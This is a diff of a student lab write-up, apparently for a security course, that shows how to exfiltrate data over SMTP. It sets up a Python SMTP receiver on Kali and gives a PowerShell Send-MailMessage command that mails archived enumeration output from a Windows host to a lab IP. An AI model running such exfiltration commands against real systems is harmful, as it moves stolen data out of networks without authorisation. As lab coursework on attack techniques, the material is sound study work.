@@ -66,18 +66,23 @@ Standard exfiltration over HTTP or Meterpreter's download channel can be detecte
 
 ### ⚡Kali⚡ 
 1. Install the SMTP server onto your system: 
+   * `sudo apt update`
    * `sudo apt install python3-aiosmtpd -y`
+<img width="643" height="287" alt="image" src="https://github.com/user-attachments/assets/8112351e-ba27-4322-88ca-7a0cc84801be" />
+
 
 2. Paste the receiver script:
-   * [Script](url)
+* vi smtp_receiver.py
+   * [smtp_receiver.py](https://github.com/sophialevasseur/SEC-335/tree/main/Week%204)
 
 3. Run the receiver script: 
-   * `python3 /home/champuser/Desktop/smtp_receiver.py`
+   * `python3 /home/champuser/smtp_receiver.py`
+<img width="578" height="223" alt="image" src="https://github.com/user-attachments/assets/13eb51d3-2c13-474e-9a4b-60ed134662fd" />
 
 ### ⚡Windows⚡ 
 4. Send the attatchments as a ps1 file using PowerShell Send-MailMessage software: 
    * `Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\archives\enum_out.tar.gz","C:\temp\archives\enum_out_7z.zip","C:\temp\archives\enum_out_pscompress.zip","C:\temp\archives\enum_out.cab" -SmtpServer 10.0.17.49 -Port 25`
-
+<img width="1032" height="210" alt="image" src="https://github.com/user-attachments/assets/8af7447d-02eb-44cf-9209-d05f838a0923" />
 
 
 # Resources: 
